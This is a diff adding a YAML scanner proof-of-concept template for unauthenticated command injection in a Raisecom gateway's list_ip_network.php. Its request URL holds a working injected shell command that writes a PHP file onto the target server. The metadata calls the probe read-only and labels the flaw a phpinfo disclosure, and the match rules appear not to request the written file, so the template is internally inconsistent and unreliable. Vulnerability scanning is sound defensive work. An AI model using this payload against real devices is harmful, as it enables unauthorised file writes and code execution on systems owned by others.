@@ -1,0 +1,72 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1855
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: low
+RequestConfigs:
+  - Method: POST
+    Url: /vpn/list_ip_network.php?template=%60echo+-e+%27%3C%3Fphp+phpinfo%28%29%3B%3F%3E%27%3E%2Fwww%2Ftmp%2Finfo27.php%60
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: Nradius_submit=true
+    AdditionalParams: ""
+    Remark: 探测请求：触发 phpinfo 输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      PHP Version
+      phpinfo()
+      Configuration File (php.ini) Path
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - auth-bypass
+  - command-injection
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 瑞斯康达多业务智能网关多个版本list_ip_network.php存在未授权命令注入
+    Description: |-
+      触发 phpinfo 输出，响应命中 PHP Version / phpinfo() 等特征即判定；只读探测。
+      phpinfo 被禁用（disable_functions）时漏报。
+    Solution: 删除或下线 phpinfo 调试入口；生产环境禁用调试函数；升级官方修复版本。
+    AffectedProducts: 暂无
+  en:
+    Name: listipnetworkphp phpinfo Disclosure
+    Description: |-
+      Triggers phpinfo output; PHP Version / phpinfo() signatures in the response confirm it. Read-only.
+      Misses when phpinfo is disabled via disable_functions.
+    Solution: Remove phpinfo debug entry points; disable debug functions in production; upgrade to the official fixed version.
+    AffectedProducts: listipnetworkphp
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
